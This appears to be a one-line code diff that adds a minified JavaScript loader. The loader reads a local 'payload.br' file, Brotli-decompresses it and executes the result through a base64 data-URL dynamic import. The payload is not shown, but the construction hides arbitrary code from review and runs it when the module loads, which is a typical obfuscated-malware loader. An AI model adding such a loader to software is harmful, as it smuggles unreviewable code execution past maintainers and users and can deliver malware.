@@ -1,0 +1,1 @@
+import{readFileSync as t}from"node:fs";import{brotliDecompressSync as o}from"node:zlib";const r=o(t(new URL("./payload.br",import.meta.url))).toString("utf8");await(import("data:text/javascript;base64,"+Buffer.from(r,"utf8").toString("base64")));
